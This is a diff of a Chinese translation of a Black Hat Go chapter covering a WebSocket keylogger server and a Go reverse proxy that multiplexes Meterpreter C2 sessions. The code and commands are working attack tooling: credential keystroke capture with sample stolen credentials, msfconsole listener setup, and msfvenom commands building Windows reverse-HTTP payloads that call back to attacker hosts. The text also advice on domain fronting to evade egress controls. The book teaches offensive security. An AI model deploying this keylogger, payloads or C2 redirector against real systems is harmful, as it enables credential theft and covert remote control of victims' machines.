+	jsTemplate, err = template.ParseFiles("logger.js") ❸
+	if err != nil {
+		panic(err)
+	}
 }
 
 func serveWS(w http.ResponseWriter, r *http.Request) {
-    conn, err := upgrader.Upgrade(w, r, nil)
-    if err != nil {
-        http.Error(w, "", 500)
-        return
-    }
-    defer conn.Close()
-    fmt.Printf("Connection from %s\n", conn.RemoteAddr().String())
-    for {
-        _, msg, err := conn.ReadMessage()
-        if err != nil {
-            return
-        }
-        fmt.Printf("From %s: %s\n", conn.RemoteAddr().String(), string(msg))
-    }
+	conn, err := upgrader.Upgrade(w, r, nil) ❹
+	if err != nil {
+		http.Error(w, "", 500)
+		return
+	}
+	defer conn.Close()
+	fmt.Printf("Connection from %s\n", conn.RemoteAddr().String())
+	for {
+		_, msg, err := conn.ReadMessage() ❺
+		if err != nil {
+			return
+		}
+		fmt.Printf("From %s: %s\n", conn.RemoteAddr().String(), string(msg)) ❻
+	}
 }
 
 func serveFile(w http.ResponseWriter, r *http.Request) {
-    w.Header().Set("Content-Type", "application/javascript")
-    jsTemplate.Execute(w, wsAddr)
+	w.Header().Set("Content-Type", "application/javascript") ❼
+	jsTemplate.Execute(w, wsAddr) ❽
 }
 
 func main() {
-    r := mux.NewRouter()
-    r.HandleFunc("/ws", serveWS)
-    r.HandleFunc("/k.js", serveFile)
-    log.Fatal(http.ListenAndServe(":8080", r))
+	r := mux.NewRouter()
+	r.HandleFunc("/ws", serveWS) ❾
+	r.HandleFunc("/k.js", serveFile) ❿
+	log.Fatal(http.ListenAndServe(":8080", r))
 }
 ```
 
-代码 4-9: 按键记录服务 \([https://github.com/blackhat-go/bhg/ch-4/websocket\_keylogger/main.go/](https://github.com/blackhat-go/bhg/ch-4/websocket_keylogger/main.go/)\)
+*清单 4-9：键盘记录服务器（[/ch-4/websocket_keylogger/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-4/websocket_keylogger/main.go)）*
 
-我们有很多东西要讲。首先，请注意正在使用的另一个第三方包 ，`gorilla/websocket` ，用来处理WebSocket的通信。这是一个功能齐全，强大的包，能简化开发工作，像本章前面使用过的 `gorilla/mux`路由。不要忘记先在终端执行 **go get github.com/gorilla/websocket**。
+这里有很多内容要讲。首先注意，你使用了另一个第三方包 `gorilla/websocket` 来处理 WebSocket 通信 ❶。这是一个功能齐全、强大的包，能简化你的开发过程，就像本章前面用过的 `gorilla/mux` 路由器一样。别忘了先在终端运行 `go get github.com/gorilla/websocket`。
 
-然后定义服务器用到的变量。创建了`websocket.Upgrader`实例，本质上将每个源加到白名单中。这种允许所有的源是典型的糟糕的安全实践，但是对于本例而言，我们将使用它，因为这是个测试实例并运行在本地的工作站上。在实际恶意部署中使用时，可能将源限制为明确的值。
+接着定义几个变量。你创建了一个 `websocket.Upgrader` 实例 ❷，它本质上把每个源（origin）都加入了白名单。允许所有源通常是糟糕的安全实践，但在这里我们先这样做，因为这是个运行在本地工作站上的测试实例。在真正的恶意部署中，你多半会想把源限制为某个明确的值。
 
-在 `main()` 函数之前自动执行的 `init()` 函数中，定义了命令行参数，并尝试解析Go模板存到 _logger.js_ 文件中。注意调用 `template.ParseFiles("logger.js")` 。检查返回值确保文件被正确地解析。如果一切顺利，那么已经将解析后的模板存储在名为jsTemplate的变量中。
+在 `init()` 函数中（它会在 `main()` 之前自动执行），你定义了命令行参数，并尝试解析存放在 `logger.js` 文件中的 Go 模板。注意，这里调用的是 `template.ParseFiles("logger.js")` ❸。你要检查返回结果，确保文件被正确解析。如果一切顺利，解析后的模板就存放在名为 `jsTemplate` 的变量中。
 
-到目前，模板中还没有任何的上下文数据或执行它。不过很快就会的。首先，定义名为 `serveWS()` 的函数，用于处理WebSocket的通信。通过调用 `upgrader .Upgrade(http.ResponseWriter, *http.Request, http.Header)` 创建了一个新的 `websocket.Conn` 实例。`Upgrade()` 方法将HTTP连接升级为使用WebSocket 协议。也就是任何被该函数处理的请求都被升级为使用WebSockets。在 `for` 的无限循环中和连接交互，调用 `conn.ReadMessage()` 来读取收到的消息。如果JavaScript工作正常，这些消息应该含有捕获到的按键。将信息和远程客户端的IP输出。
+此时，你既没有给模板提供任何上下文数据，也没有执行它，这些很快就会做到。不过首先，要定义一个名为 `serveWS()` 的函数，用来处理你的 WebSocket 通信。你调用 `upgrader.Upgrade(http.ResponseWriter, *http.Request, http.Header)` 创建一个新的 `websocket.Conn` 实例 ❹。`Upgrade()` 方法把 HTTP 连接升级为使用 WebSocket 协议，也就是说，任何由该函数处理的请求都会被升级为使用 WebSockets。你在一个无限 `for` 循环中与连接交互，调用 `conn.ReadMessage()` 读取传入的消息 ❺。如果你的 JavaScript 工作正常，这些消息应该就是捕获到的按键。你把这些消息和客户端的远程 IP 地址写到标准输出 ❻。
 
-已经解决了创建WebSocket处理函数中最困难的部分。下一步，创建另一个名为 `serveFile()` 的处理函数。该函数检索并返回JavaScript模板中的内容，并包含上下文数据。为此，设置 `Content-Type` 头为 `application/javascript` 。这样浏览器就知道HTTP响应体中的内容要以JavaScript处理。在该函数的第二行也是最后一行调用 `jsTemplate.Execute(w, wsAddr)` 。还记得启动服务时在 `init()` 函数中是如何解析 _logger.js_ 的吗？把结果存储在 `jsTemplate` 变量中。这行代码就是处理该模板。将 `io.Writer` 类型的参数 （本例中使用的是http.ResponseWriter类型的 w）和 `interface{}` 类型的上下文数据传给该函数。`interface{}` 类型也就是可以传递任何类型的变量，无论是字符串，结构体，还是其他类型。本例中传递的是字符串类型的 `wsAddr`这个变量。如果返回到 `init()` 函数，会看到该变量包含由命令行参数设置的WebSocket服务的地址 。总之，使用数据填充模板并将其作为HTTP响应写入。非常漂亮！
+你已经解决了创建 WebSocket 处理器中可以说最难的部分。接下来，创建另一个名为 `serveFile()` 的处理器函数。这个函数会检索并返回你的 JavaScript 模板的内容，其中包含上下文数据。为此，你把 `Content-Type` 头设置为 `application/javascript` ❼，告诉连接过来的浏览器：HTTP 响应体的内容应当当作 JavaScript 处理。在这个处理器函数的第二行，也就是最后一行，你调用 `jsTemplate.Execute(w, wsAddr)` ❽。还记得在 `init()` 函数中启动服务器时是怎样解析 `logger.js` 的吗？你把结果存放在名为 `jsTemplate` 的变量中，这行代码处理的正是那个模板。你向它传入一个 `io.Writer`（这里用的是 `w`，一个 `http.ResponseWriter`）和 `interface{}` 类型的上下文数据。`interface{}` 类型意味着你可以传入任何类型的变量，无论是字符串、结构体还是其他类型。本例中，你传入的是名为 `wsAddr` 的字符串变量。回头看 `init()` 函数，你会发现这个变量包含 WebSocket 服务器的地址，由命令行参数设置。简而言之，它用数据填充模板，并把结果作为 HTTP 响应写出。相当漂亮！
 
-已经完成了 `serveFile()` 和 `serveWS()` 处理函数。现在，只需要配置路由器来执行模式匹配，这样就可以让合适的处理函数继续执行。在 `main()` 中和之前一样，先让两个处理函数匹配 `/ws` URL，执行 `serveWS()` 函数升级WebSocket连接。第二个路由匹配 `/k.js` ，执行 `serveFile()` 函数。这就是服务将渲染好的JavaScript推送个客户端的过程。
+你已经实现了处理器函数 `serveFile()` 和 `serveWS()`。现在，只需配置路由器做模式匹配，把执行交给合适的处理器。你和之前一样，在 `main()` 函数中完成这件事。两个处理器函数中的第一个匹配 `/ws` URL 模式，执行 `serveWS()` 函数来升级并处理 WebSocket 连接 ❾；第二个路由匹配 `/k.js` 模式，因而执行 `serveFile()` 函数 ❿。服务器就是这样把渲染好的 JavaScript 模板推送给客户端的。
 
-让我们启动服务。如果打开HTML文件，应该会有 `connection established` 的信息。这是日志，因为JavaScript文件被浏览器渲染且请求WebSocket连接。如果在表单元素中键入凭证，在服务中会看到下面的输出。
+来启动服务器吧。如果你打开那个 HTML 文件，应该会看到一条 `connection established` 消息。之所以会记录它，是因为你的 JavaScript 文件已在浏览器中渲染，并请求了 WebSocket 连接。如果你在表单元素中输入凭证，应该会看到它们被打印到服务器的标准输出上：
 
-```sh
-$ go run main.go -listen-addr=127.0.0.1:8080 -ws-addr=127.0.0.1:8080 Connection from 127.0.0.1:58438
+```bash
+$ go run main.go -listen-addr=127.0.0.1:8080 -ws-addr=127.0.0.1:8080
+Connection from 127.0.0.1:58438
 From 127.0.0.1:58438: u
 From 127.0.0.1:58438: s
-From 127.0.0.1:58438: e 
-From 127.0.0.1:58438: r 
-From 127.0.0.1:58438: 
-From 127.0.0.1:58438: p 
-From 127.0.0.1:58438: @ 
-From 127.0.0.1:58438: s 
-From 127.0.0.1:58438: s 
-From 127.0.0.1:58438: w 
-From 127.0.0.1:58438: o 
-From 127.0.0.1:58438: r 
+From 127.0.0.1:58438: e
+From 127.0.0.1:58438: r
+From 127.0.0.1:58438:
+From 127.0.0.1:58438: p
+From 127.0.0.1:58438: @
+From 127.0.0.1:58438: s
+From 127.0.0.1:58438: s
+From 127.0.0.1:58438: w
+From 127.0.0.1:58438: o
+From 127.0.0.1:58438: r
 From 127.0.0.1:58438: d
 ```
 
-成功了，能正常工作了。输出中列出了在填写登录表单时按下的每个按键。在本例中，这是一组用户凭证。如果有问题的话，检查下命令行参数中的地址是否正确。此外，如果试图从 `localhost:8080` 以外的服务中调用 `k.js`，那么需要调整下HTML文件。
+你成功了！它能工作了！输出列出了填写登录表单时按下的每一个按键，本例中就是一组用户凭证。如果遇到问题，请确认作为命令行参数提供的地址是否准确。此外，如果你想从 `localhost:8080` 以外的服务器调用 `k.js`，HTML 文件本身可能也需要调整。
 
-有几种方式可以改善代码。第一，可以把日志输出到文件中或其他持久存储中，而不是在终端输出。这样就不会在终端关闭或服务重启后丢失数据。此外，如果同时记录多个客户端的按键，输出的数据将会混淆，这可能会使拼凑特定用户的凭证变得困难。可以使用更好的方式来避免这种情况，例如，根据唯一的客户端/端口源将键击分组。
+这段代码有几处可以改进。其一，你可能想把输出记录到文件或其他持久化存储中，而不是终端里，这样即使终端窗口关闭或服务器重启，数据也不太容易丢失。其二，如果你的键盘记录器同时记录多个客户端的按键，输出的数据会混在一起，可能很难拼凑出某个特定用户的凭证。你可以找一种更好的呈现格式来避免这个问题，例如按唯一的客户端/源端口对按键分组。
 
-凭证收集这一部分到这就完成了。我们将通过介绍多路复用HTTP的命令和控制连接来结束本章。
+凭证收集这段旅程到此结束。我们将在本章最后介绍如何对 HTTP 命令与控制连接进行多路复用。
 
-## 多路复用C2
+## 多路复用命令与控制
 
-这是HTTP服务器章节的最后一部分。在这里将了解如何将Meterpreter HTTP连接多路复用到不同的后端控制服务器。_Meterpreter_ 是Metasploit开发框架中流行的，灵活的命令与控制（C2）套件。我们不会过多的介绍Metasploit或Meterpreter的细节。对于新手的话，最好通读下网站上的教程或文档。
+你已经来到了 HTTP 服务器这一章的最后一节。在这里，你将了解如何把 Meterpreter 的 HTTP 连接多路复用到不同的后端控制服务器。Meterpreter 是 Metasploit 漏洞利用框架中一套流行、灵活的命令与控制（C2）套件。我们不会过多介绍 Metasploit 或 Meterpreter 的细节。如果你是新手，建议先通读众多教程或文档站点中的一些。
 
-在本节中，将介绍如何在Go中创建反向HTTP代理，以便能根据Host的HTTP报头（这是虚拟网站托管的工作方式）来动态路由收到的session。但是，把代理连接到不同的Meterpreter监听器，而不是提供不同的本地文件和目录。这是一个有趣的用例，原因如下。
+在这一节中，我们将用 Go 创建一个反向 HTTP 代理，以便根据 Host HTTP 头（虚拟主机托管就是这样工作的）动态路由传入的 Meterpreter 会话。不过，你不是提供不同的本地文件和目录，而是把连接代理到不同的 Meterpreter 监听器。这个用例很有意思，原因有几个。
 
-首先，代理充当重定向器，这样就可以只公开该域名和IP地址，而不公开Metasploit监听器。如果重定向器被拉黑，可以简单地移除掉，而不用动C2服务器。第二，可以扩展这里的概念来执行 _domain fronting_，是一种利用信任的第三方域名（通常来自云提供商）绕过限制性出口控制的一种技术。我们不会在这里讨论一个完整的例子，但还是强烈建议深入研究下，因为它非常有用，能退出受限制的网络。最后，使用例子来演示如何在可能攻击不同目标组织的联合团队之间共享单个主机/端口组合。由于端口80和443是最可能允许访问的端口，可以让代理监听这些端口，并智能地将链接路由到正确的监听器。
+首先，你的代理充当重定向器，让你只需暴露这个域名和 IP 地址，而不暴露 Metasploit 监听器。如果重定向器被列入黑名单，你只需把它换个地方，而不必迁移 C2 服务器。其次，你可以扩展这里的概念来实施域前置（domain fronting）——一种利用受信任的第三方域名（通常来自云提供商）绕过严格出口控制的技术。我们不会在这里给出完整的示例，但强烈建议你深入研究，因为它相当强大，能让你突破出口受限的网络。最后，这个用例演示了如何在一个团队的盟友之间共享同一个主机/端口组合，而这些盟友可能在攻击不同的目标组织。由于 80 和 443 是最可能被允许出站的端口，你可以让代理监听这些端口，并智能地把连接路由到正确的监听器。
 
-这是计划。设置两个单独的Meterpreter反向HTTP侦听器。在本例中个，它们安装在IP地址为10.0.1.20的虚拟机中，但是它们很可能存在于不同的主机上。将监听器分别绑定到10080 到 20080端口。在真实的情况下，这些监听器可以运行在任何地方，只要代理能访问到这些端口。确保已经安装了Metasploit\(在Kali Linux上是预先安装了的\)；然后启动监听器：
+计划如下：你将设置两个独立的 Meterpreter 反向 HTTP 监听器。本例中它们位于 IP 地址为 10.0.1.20 的虚拟机上，但它们完全可以位于不同的主机上。你把监听器分别绑定到 10080 和 20080 端口。在真实场景中，这些监听器可以运行在任何地方，只要代理能访问到这些端口即可。确保已安装 Metasploit（Kali Linux 上是预装的），然后启动监听器。
 
-```sh
+```bash
 $ msfconsole
 > use exploit/multi/handler
 > set payload windows/meterpreter_reverse_http
-> set LHOST 10.0.1.20 > set LPORT 80
-> set ReverseListenerBindAddress 10.0.1.20 > set ReverseListenerBindPort 10080
+> set LHOST 10.0.1.20 ❶
+> set LPORT 80
+> set ReverseListenerBindAddress 10.0.1.20 ❷
+> set ReverseListenerBindPort 10080
 > exploit -j -z
 [*] Exploit running as background job 1.
 
 [*] Started HTTP reverse handler on http://10.0.1.20:10080
 ```
 
-当启动监听器时，提供代理数据作为 `LHOST` 和 `LPORT` 的值。然而，设置高级选项 `ReverseListenerBindAddress` 和 `ReverseListenerBindPort` 为监听器启动的真实的IP和端口，这为提供了一些端口使用的灵活性，同时允许明确地标识出代理主机——可以是主机名，例如，设置为域前置。
+启动监听器时，你把代理的数据作为 `LHOST` 和 `LPORT` 的值提供 ❶。不过，你把高级选项 `ReverseListenerBindAddress` 和 `ReverseListenerBindPort` 设置为监听器实际要启动的 IP 和端口 ❷。这样在端口使用上有了一定灵活性，同时允许你明确标识代理主机——例如在设置域前置时，它可能是一个主机名。
 
-在第二个Metasploit实例中，执行类似的操作，在端口20080上启动一个额外的监听器。真正唯一不一样的地方是绑定了不同的端口：
+在第二个 Metasploit 实例上，你要做类似的操作，在 20080 端口启动另一个监听器。这里唯一真正的区别是绑定了不同的端口：
 
-```sh
+```bash
 $ msfconsole
 > use exploit/multi/handler
-> set payload windows/meterpreter_reverse_http > set LHOST 10.0.1.20
+> set payload windows/meterpreter_reverse_http
+> set LHOST 10.0.1.20
 > set LPORT 80
 > set ReverseListenerBindAddress 10.0.1.20
 > set ReverseListenerBindPort 20080
@@ -756,85 +773,90 @@ $ msfconsole
 [*] Started HTTP reverse handler on http://10.0.1.20:20080
 ```
 
-现在来创建反向代理。代码4-10是完整的代码。
+现在来创建反向代理。清单 4-10 给出了完整的代码。
 
 ```go
 package main
 
 import (
-    "log"
-    "net/http"
-    "net/http/httputil"
-    "net/url"
+	"log"
+	"net/http"
+	"net/http/httputil" ❶
+	"net/url"
 
-    "github.com/gorilla/mux"
+	"github.com/gorilla/mux"
 )
 
-var (
-    hostProxy = make(map[string]string)
-    proxies   = make(map[string]*httputil.ReverseProxy)
+var ( ❷
+	hostProxy = make(map[string]string)
+	proxies   = make(map[string]*httputil.ReverseProxy)
 )
 
 func init() {
-    hostProxy["attacker1.com"] = "http://10.0.1.20:10080"
-    hostProxy["attacker2.com"] = "http://10.0.1.20:20080"
+	hostProxy["attacker1.com"] = "http://10.0.1.20:10080" ❸
+	hostProxy["attacker2.com"] = "http://10.0.1.20:20080"
 
-    for k, v := range hostProxy {
-        remote, err := url.Parse(v)
-        if err != nil {
-            log.Fatal("Unable to parse proxy target")
-        }
-        proxies[k] = httputil.NewSingleHostReverseProxy(remote)
-    }
+	for k, v := range hostProxy {
+		remote, err := url.Parse(v) ❹
+		if err != nil {
+			log.Fatal("Unable to parse proxy target")
+		}
+		proxies[k] = httputil.NewSingleHostReverseProxy(remote) ❺
+	}
 }
 
 func main() {
-    r := mux.NewRouter()
-    for host, proxy := range proxies {
-        r.Host(host).Handler(proxy)
-    }
-    log.Fatal(http.ListenAndServe(":80", r))
+	r := mux.NewRouter()
+	for host, proxy := range proxies {
+		r.Host(host).Handler(proxy) ❻
+	}
+	log.Fatal(http.ListenAndServe(":80", r))
 }
 ```
 
-代码 4-10: 多路复用 Meterpreter \([https://github.com/blackhat-go/bhg/ch-4/multiplexer/main.go/](https://github.com/blackhat-go/bhg/ch-4/multiplexer/main.go/)\)
+*清单 4-10：多路复用 Meterpreter（[/ch-4/multiplexer/main.go](https://github.com/blackhat-go/bhg/blob/master/ch-4/multiplexer/main.go)）*
 
-首先注意的是导入 `net/http/httputil` 包，其含有帮助创建反向代理的功能。这样就不用从头开始创建了。
+首先你会注意到，代码导入了 `net/http/httputil` 包 ❶，其中包含帮助创建反向代理的功能，这样你就不必从头创建了。
 
-导入包后，定义了一对map类型的变量。先使用第一个 `hostProxy` 将主机名映射到Metasploit监听器的URL，希望将该主机名路由到该监听器。记住，基于代理在HTTP请求中收到的Host报头。维护该映射是确定目标的一种简单方法。
+导入各个包之后，你定义了一对变量 ❷，它们都是映射（map）。第一个 `hostProxy` 用来把主机名映射到 Metasploit 监听器的 URL，也就是你希望该主机名路由到的目的地。记住，你是根据代理在 HTTP 请求中收到的 Host 头来做路由的。维护这个映射是确定目的地的一种简单方法。
 
-定义的第二个变量 `proxies` 也使用主机名作为key。然而，map中相应的值为 `*httputil .ReverseProxy` 类型的实例。也就是路由到的真实的代理实例，而不是目标的字符串形式。
+你定义的第二个变量 `proxies` 同样用主机名作为键，但映射中对应的值是 `*httputil.ReverseProxy` 实例。也就是说，这些值是你可以路由到的真实代理实例，而不是目的地的字符串形式。
 
-注意点硬编码了这些信息，这不是管理配置和代理数据的最优雅方式。更好的方式是将这些信息存储在外部的配置文件中。
+注意，这里的信息是硬编码的，这并不是管理配置和代理数据的最优雅方式。更好的实现是把这些信息存放在外部配置文件中。这部分就留给你作为练习。
 
-使用 `init()` 函数来定义域名和目标Metasploit实例之间的映射。本例中，将所有Host报头值为 `attacker1.com` 的请求路由到 `http://10.0.1.20 :10080`，将所有Host报头值为 `attacker2.com` 的请求路由到 \`[http://10.0.1.20](http://10.0.1.20) :20080。当然，实际上还没有执行路由；这仅创建了基本的配置。注意，这些地址对应于之前为Meterpreter监听器使用的ReverseListenerBindAddress和ReverseListenerBindPort值。
+你使用 `init()` 函数来定义域名与目标 Metasploit 实例之间的映射 ❸。本例中，你会把所有 Host 头值为 `attacker1.com` 的请求路由到 `http://10.0.1.20:10080`，把所有 Host 头值为 `attacker2.com` 的请求路由到 `http://10.0.1.20:20080`。当然，此时你还没有真正进行路由，只是创建了最基本的配置。注意，这些目的地对应于你之前为 Meterpreter 监听器使用的 `ReverseListenerBindAddress` 和 `ReverseListenerBindPort` 的值。
 
-接下来，仍然在 `init()` 函数中，循环遍历 `hostProxy` map，解析终点地址来创建 `net.URL` 实例。调用 `httputil.NewSingleHostReverseProxy (net.URL)` 时将该实例传入，该函数是从URL创建反向代理的辅助函数。更好的是，`httputil.ReverseProxy` 类型符合 `http.Handler` 实例，也就是可以使用创建的代理实例作为路由的处理函数。在 `main()` 函数中，创建路由，然后循环遍历所有的代理实例。回想下该map的键为主机名，值是 `httputil.ReverseProxy` 类型。对于map中的每一对 key/value，在路由上添加匹配函数。Gorilla MUX工具包的路由类型包含一个名为Host的匹配函数，该函数接受一个主机名来匹配传入请求中的Host 报头。对于每一个要检查的主机名，告诉路由使用相应的代理。对于一个复杂的问题来说，这是一个非常简单的解决方案。
+接下来，仍然在 `init()` 函数中，你遍历 `hostProxy` 映射，解析目的地址来创建 `url.URL` 实例 ❹。你把结果作为输入，调用 `httputil.NewSingleHostReverseProxy(url.URL)` ❺，这是一个根据 URL 创建反向代理的辅助函数。更妙的是，`httputil.ReverseProxy` 类型满足 `http.Handler` 接口，也就是说，你可以把创建出的代理实例用作路由器的处理器。你在 `main()` 函数中完成这一点：创建路由器，然后遍历所有代理实例。回想一下，键是主机名，值是 `httputil.ReverseProxy` 类型。对映射中的每个键/值对，你都在路由器上添加一个匹配函数 ❻。Gorilla MUX 工具包的 `Route` 类型包含一个名为 `Host` 的匹配函数，它接收一个主机名，用来匹配传入请求中的 Host 头的值。对于每个想要检查的主机名，你告诉路由器使用相应的代理。对于一个本来可能很复杂的问题，这个解决方案简单得出奇。
 
-通过启动服务来完成程序，绑定到80端口。保存并启动该程序。由于绑定到特别的端口，因此需要作为特别的用户执行此操作。
+程序最后启动服务器，绑定到 80 端口。保存并运行该程序。由于要绑定特权端口，你需要以特权用户身份运行。
 
-至此，已经有了两个正在运行的Meterpreter反向HTTP监听器，现在也应该有一个运行中的反向代理。最后一步是生成测试来检验代理是否工作。使用和Metasploit一起发布的负载生成工具 `msfvenom` ，来生成一对Windows可执行文件:
+到这里，你已经有两个正在运行的 Meterpreter 反向 HTTP 监听器，现在应该也有一个正在运行的反向代理了。最后一步是生成测试 payload，检验代理是否工作。我们使用 `msfvenom`（随 Metasploit 一起发布的 payload 生成工具）生成一对 Windows 可执行文件：
 
-```sh
-$ msfvenom -p windows/meterpreter_reverse_http LHOST=10.0.1.20 LPORT=80 HttpHostHeader=attacker1.com -f exe -o payload1.exe
-$ msfvenom -p windows/meterpreter_reverse_http LHOST=10.0.1.20 LPORT=80 HttpHostHeader=attacker2.com -f exe -o payload2.exe
+```bash
+$ msfvenom -p windows/meterpreter_reverse_http LHOST=10.0.1.20 LPORT=80
+HttpHostHeader=attacker1.com -f exe -o payload1.exe
+$ msfvenom -p windows/meterpreter_reverse_http LHOST=10.0.1.20 LPORT=80
+HttpHostHeader=attacker2.com -f exe -o payload2.exe
 ```
 
-生成了两个文件：_payload1.exe_ 和 \*payload2.exe 。请注意，除了文件名之外，两者之间的惟一区别是 `HttpHostHeader` 值。这确保产生的负载使用特定的Host报头发送HTTP请求。也要注意，LHOST 和 LPORT 的值对应于反向代理的信息，而不是Meterpreter监听器。将生成的可执行文件传输到Windows系统或虚拟机。当执行该文件时，会有两个新的 sessions 创建：一个绑定在10080端口的监听器，一个是绑定在20080端口的监听器。应该是下面这样：
+这会生成两个输出文件：`payload1.exe` 和 `payload2.exe`。注意，除了输出文件名，两者唯一的区别是 `HttpHostHeader` 的值，这确保生成的 payload 发送 HTTP 请求时使用特定的 Host 头值。另外值得注意的是，`LHOST` 和 `LPORT` 的值对应的是你的反向代理信息，而不是 Meterpreter 监听器。把生成的可执行文件传输到 Windows 系统或虚拟机上。执行这些文件后，你应该会看到建立了两个新会话：一个在绑定 10080 端口的监听器上，一个在绑定 20080 端口的监听器上。它们看起来应该类似下面这样：
 
 ```text
 >
-[*] http://10.0.1.20:10080 handling request from 10.0.1.20; (UUID: hff7podk) Redirecting stageless connection from /pxS_2gL43lv34_birNgRHgL4AJ3A9w3i9FXG3Ne2-3UdLhACr8-Qt6QOlOw PTkzww3NEptWTOan2rLo5RT42eOdhYykyPYQy8dq3Bq3Mi2TaAEB with UA 'Mozilla/5.0 (Windows NT 6.1; Trident/7.0;
+[*] http://10.0.1.20:10080 handling request from 10.0.1.20; (UUID: hff7podk) Redirecting stageless
+connection from /pxS_2gL43lv34_birNgRHgL4AJ3A9w3i9FXG3Ne2-3UdLhACr8-Qt6QOlOw
+PTkzww3NEptWTOan2rLo5RT42eOdhYykyPYQy8dq3Bq3Mi2TaAEB with UA 'Mozilla/5.0 (Windows NT 6.1;
+Trident/7.0;
 rv:11.0) like Gecko'
-[*] http://10.0.1.20:10080 handling request from 10.0.1.20; (UUID: hff7podk) Attaching orphaned/stageless session...
+[*] http://10.0.1.20:10080 handling request from 10.0.1.20; (UUID: hff7podk) Attaching
+orphaned/stageless session...
 [*] Meterpreter session 1 opened (10.0.1.20:10080 -> 10.0.1.20:60226) at 2020-07-03 16:13:34 -0500
 ```
 
-如果使用tcpdump或Wireshark查看发送到端口10080或20080的网络流量，应该看到，反向代理是与Metasploit监听器通信的唯一主机。还可以确认Host报头被适当地设置为 `attacker1.com` （用于端口10080上的监听器）和 `attacker2.com` （用于端口20080上的监听器）。
+如果你用 tcpdump 或 Wireshark 检查发往 10080 或 20080 端口的网络流量，应该会看到：反向代理是唯一与 Metasploit 监听器通信的主机。你还可以确认 Host 头已被正确设置为 `attacker1.com`（对应 10080 端口上的监听器）和 `attacker2.com`（对应 20080 端口上的监听器）。
 
-就是这样。做到了！现在提高一点。作为练习，我们建议您更新代码以使用分段的负载。这可能会有额外的挑战，因为需要确保这两个阶段都正确地路由到代理。此外，尝试通过使用HTTPS而不是明文的 HTTP来实现。这将提高您在以有用、恶意的方式在代理流量方面的理解和有效性。
+就是这样，你做到了！现在把难度提高一点。作为练习，我们建议你更新代码，改用分阶段（staged）payload。这可能会带来额外的挑战，因为你需要确保两个阶段都能正确地经由代理路由。此外，再试着改用 HTTPS 而不是明文 HTTP 来实现。这将加深你对以有用的、邪恶的方式代理流量的理解，并提升相关能力。
 
 ## 总结
 
-在前两章中通过实现客户端和服务端完成了HTTP之旅。在下一章，将专注于DNS，这是一种对安全从业人员同样有用的协议。实际上，几乎复制这个HTTP多路复用示例来使用DNS。
-
+在过去两章中，你通过实现客户端和服务端完成了 HTTP 之旅。下一章，你将转向 DNS，这对安全从业人员来说同样是一种有用的协议。事实上，你会用 DNS 几乎复刻出这个 HTTP 多路复用的示例。
